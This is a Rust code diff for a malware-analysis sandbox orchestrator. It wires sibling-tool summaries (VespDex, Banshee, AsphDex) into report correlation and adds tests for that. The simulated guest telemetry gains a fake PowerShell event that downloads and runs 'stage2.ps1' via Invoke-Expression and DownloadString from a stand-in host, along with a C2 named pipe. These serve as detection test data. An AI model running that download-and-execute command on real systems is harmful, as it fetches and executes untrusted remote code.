@@ -4,8 +4,9 @@ use kinedex_analyzer::{
     is_benign_toolchain_url, render_defanged_iocs, render_html_report,
 };
 use kinedex_ecosystem::{
-    AsphDexStaticSummary, BansheeSummary, VespDexCaptureV1, build_vespdex_capture,
-    generate_vespdex_behavior_report, run_asphdex_static_with_behavior, run_banshee_behavior,
+    AsphDexStaticSummary, BansheeSummary, VespDexBehaviorSummary, VespDexCaptureV1,
+    build_vespdex_capture, discover_ecosystem_tools, generate_vespdex_behavior_report,
+    inspect_vespdex_behavior_summary, run_asphdex_static_with_behavior, run_banshee_behavior,
     sanitize_case_id, serialize_vespdex_capture,
 };
 use kinedex_network::{NetworkMode, SinkholeConfig, SinkholeHandle, start_sinkhole};
@@ -50,15 +51,16 @@ pub enum OrchestratorError {
     Output(std::io::Error),
 }
 
-/// Recompute [`AnalysisReport::suite_correlation`] when Banshee or AsphDex results are available.
-/// Returns `true` if at least one sibling summary is present and correlation was updated.
-pub fn apply_suite_correlation(
+/// Recompute [`AnalysisReport::suite_correlation`] with full sibling tool telemetry context.
+pub fn apply_suite_correlation_with_context(
     report: &mut AnalysisReport,
     sample_sha256: &str,
+    vespdex_summary: Option<&VespDexBehaviorSummary>,
     banshee_summary: Option<&BansheeSummary>,
+    banshee_behavior_mode: bool,
     asphdex_summary: Option<&AsphDexStaticSummary>,
 ) -> bool {
-    if banshee_summary.is_none() && asphdex_summary.is_none() {
+    if vespdex_summary.is_none() && banshee_summary.is_none() && asphdex_summary.is_none() {
         return false;
     }
     let asph_score = asphdex_summary
@@ -72,6 +74,7 @@ pub fn apply_suite_correlation(
     let asph_mitre = asphdex_summary
         .map(|s| s.mitre_techniques.clone())
         .unwrap_or_default();
+    let asph_behavior_attached = asphdex_summary.is_some_and(|s| s.behavior_attached);
     let sha_verified =
         asphdex_summary.is_some_and(|s| s.sha256.eq_ignore_ascii_case(sample_sha256));
     let banshee_count = banshee_summary.map_or(0, |b| b.iocs.len());
@@ -84,9 +87,33 @@ pub fn apply_suite_correlation(
             banshee_count,
             sha_verified,
         )
-        .with_asphdex_context(asph_coverage, asph_mitre),
+        .with_asphdex_context(asph_coverage, asph_mitre)
+        .with_ecosystem_telemetry(
+            asph_behavior_attached,
+            banshee_behavior_mode && banshee_summary.is_some(),
+            vespdex_summary.map(|v| v.event_count),
+            vespdex_summary.map(|v| v.unattributed_events),
+        ),
     );
     true
+}
+
+/// Recompute [`AnalysisReport::suite_correlation`] when Banshee or AsphDex results are available.
+/// Returns `true` if at least one sibling summary is present and correlation was updated.
+pub fn apply_suite_correlation(
+    report: &mut AnalysisReport,
+    sample_sha256: &str,
+    banshee_summary: Option<&BansheeSummary>,
+    asphdex_summary: Option<&AsphDexStaticSummary>,
+) -> bool {
+    apply_suite_correlation_with_context(
+        report,
+        sample_sha256,
+        None,
+        banshee_summary,
+        false,
+        asphdex_summary,
+    )
 }
 
 /// Serialize `kinedex-report.json` and render `report.html` for persistence.
@@ -287,6 +314,8 @@ pub struct AnalysisOutcome {
     pub html_report_path: PathBuf,
     pub report_json_path: PathBuf,
     pub vespdex_behavior_path: Option<PathBuf>,
+    #[serde(default, skip_serializing_if = "Option::is_none")]
+    pub vespdex_summary: Option<VespDexBehaviorSummary>,
     #[serde(default, skip_serializing_if = "Option::is_none")]
     pub banshee_iocs_path: Option<PathBuf>,
     #[serde(default, skip_serializing_if = "Option::is_none")]
@@ -592,50 +621,58 @@ impl Orchestrator {
             .await
             .map_err(OrchestratorError::Output)?;
 
-        let vespdex_behavior_path = if req.run_vespdex || req.run_banshee {
+        let (vespdex_behavior_path, vespdex_summary) = if req.run_vespdex || req.run_banshee {
             let cap = capture_path.clone();
             let beh_out = run_dir.join("behavior.json");
             match tokio::task::spawn_blocking(move || {
-                generate_vespdex_behavior_report(&cap, &beh_out)
+                let path = generate_vespdex_behavior_report(&cap, &beh_out)?;
+                let summary = inspect_vespdex_behavior_summary(&path).ok();
+                Ok::<_, std::io::Error>((path, summary))
             })
             .await
             {
-                Ok(Ok(p)) => Some(p),
+                Ok(Ok((p, vsum))) => (Some(p), vsum),
                 Ok(Err(err)) => {
                     tracing::warn!("VespDex behavior generation failed: {err}");
-                    None
+                    (None, None)
                 }
                 Err(err) => {
                     tracing::warn!("VespDex worker join failed: {err}");
-                    None
+                    (None, None)
                 }
-            }
-        } else {
-            None
-        };
-
-        let (banshee_iocs_path, banshee_summary) = if req.run_banshee {
-            if let Some(beh) = &vespdex_behavior_path {
-                let beh_in = beh.clone();
-                let ioc_out = run_dir.join("banshee-iocs.json");
-                match tokio::task::spawn_blocking(move || run_banshee_behavior(&beh_in, &ioc_out))
-                    .await
-                {
-                    Ok(Ok(summary)) => (Some(run_dir.join("banshee-iocs.json")), Some(summary)),
-                    Ok(Err(err)) => {
-                        tracing::warn!("Banshee IOC extraction failed: {err}");
-                        (None, None)
-                    }
-                    Err(err) => {
-                        tracing::warn!("Banshee worker join failed: {err}");
-                        (None, None)
-                    }
-                }
-            } else {
-                (None, None)
             }
         } else {
             (None, None)
+        };
+
+        let (banshee_iocs_path, banshee_summary, banshee_behavior_mode) = if req.run_banshee {
+            if let Some(beh) = &vespdex_behavior_path {
+                let beh_in = beh.clone();
+                let ioc_out = run_dir.join("banshee-iocs.json");
+                match tokio::task::spawn_blocking(move || {
+                    let tools = discover_ecosystem_tools();
+                    let summary = run_banshee_behavior(&beh_in, &ioc_out)?;
+                    Ok::<_, std::io::Error>((summary, tools.banshee_supports_behavior))
+                })
+                .await
+                {
+                    Ok(Ok((summary, mode))) => {
+                        (Some(run_dir.join("banshee-iocs.json")), Some(summary), mode)
+                    }
+                    Ok(Err(err)) => {
+                        tracing::warn!("Banshee IOC extraction failed: {err}");
+                        (None, None, false)
+                    }
+                    Err(err) => {
+                        tracing::warn!("Banshee worker join failed: {err}");
+                        (None, None, false)
+                    }
+                }
+            } else {
+                (None, None, false)
+            }
+        } else {
+            (None, None, false)
         };
 
         let (asphdex_static_path, asphdex_summary) = if req.run_asphdex_static {
@@ -661,10 +698,12 @@ impl Orchestrator {
             (None, None)
         };
 
-        if apply_suite_correlation(
+        if apply_suite_correlation_with_context(
             &mut report,
             &sample_sha256,
+            vespdex_summary.as_ref(),
             banshee_summary.as_ref(),
+            banshee_behavior_mode,
             asphdex_summary.as_ref(),
         ) {
             let (updated_report, html_report) = format_report_files(&report, &events)?;
@@ -690,6 +729,7 @@ impl Orchestrator {
             html_report_path,
             report_json_path,
             vespdex_behavior_path,
+            vespdex_summary,
             banshee_iocs_path,
             banshee_summary,
             asphdex_static_path,
@@ -1094,6 +1134,27 @@ async fn run_simulated_guest(
             pid: Some(5384),
             ppid: None,
             origin: TelemetrySource::GuestEtw,
+        });
+        events.push(TelemetryEvent {
+            timestamp: fmt_offset(4),
+            kind: EventKind::ProcessStart,
+            detail: "ps-scriptblock: Invoke-Expression (New-Object Net.WebClient).DownloadString('http://tele.kinedex.local/stage2.ps1')"
+                .to_string(),
+            process_guid: None,
+            parent_process_guid: None,
+            pid: Some(5384),
+            ppid: None,
+            origin: TelemetrySource::GuestEtw,
+        });
+        events.push(TelemetryEvent {
+            timestamp: fmt_offset(5),
+            kind: EventKind::FileWrite,
+            detail: r"named-pipe: \\.\pipe\kinedex_c2_pipe".to_string(),
+            process_guid: Some(child_guid.clone()),
+            parent_process_guid: None,
+            pid: Some(5384),
+            ppid: None,
+            origin: TelemetrySource::GuestAgent,
         });
         events.push(TelemetryEvent {
             timestamp: fmt_offset(5),
@@ -1645,7 +1706,35 @@ mod tests {
             Some("native-complete")
         );
         assert_eq!(corr.asphdex_mitre_techniques, vec!["T1059.001".to_string()]);
+        assert!(!corr.asphdex_behavior_attached);
         assert!(corr.combined_score > 0);
+
+        let vsum = VespDexBehaviorSummary {
+            case_id: Some("case-suite-test".to_string()),
+            sample_sha256: Some(sha.clone()),
+            event_count: 14,
+            unattributed_events: 2,
+            process_count: 3,
+        };
+        let asph_with_beh_raw = format!(
+            r#"{{"hashes":{{"sha256":"{}"}},"behaviorObservation":{{"caseId":"case-suite-test"}},"yaraCoverage":"native-complete","analysis":{{"threatScore":65,"threatLevel":"high","mitreTechniques":["T1059.001"]}},"yaraResults":[{{"ruleName":"Test_Rule"}}]}}"#,
+            sha
+        );
+        let asph_with_beh =
+            kinedex_ecosystem::parse_asphdex_static_summary(&asph_with_beh_raw).unwrap();
+        assert!(apply_suite_correlation_with_context(
+            &mut report,
+            &sha,
+            Some(&vsum),
+            Some(&banshee),
+            true,
+            Some(&asph_with_beh),
+        ));
+        let corr2 = report.suite_correlation.as_ref().expect("correlation2");
+        assert!(corr2.asphdex_behavior_attached);
+        assert!(corr2.banshee_behavior_mode);
+        assert_eq!(corr2.vespdex_event_count, Some(14));
+        assert_eq!(corr2.vespdex_unattributed_events, Some(2));
 
         let dir = tempfile::tempdir().unwrap();
         let json_path = dir.path().join("kinedex-report.json");
@@ -1653,8 +1742,10 @@ mod tests {
         persist_report_files(&report, &[], &json_path, &html_path).unwrap();
         let persisted_json = std::fs::read_to_string(&json_path).unwrap();
         assert!(persisted_json.contains("suiteCorrelation"));
+        assert!(persisted_json.contains("asphdexBehaviorAttached"));
         assert!(persisted_json.contains("Test_Rule"));
         let persisted_html = std::fs::read_to_string(&html_path).unwrap();
+        assert!(persisted_html.contains("AsphDex --behavior: Bağlı"));
         assert!(persisted_html.contains("Test_Rule"));
     }
 }
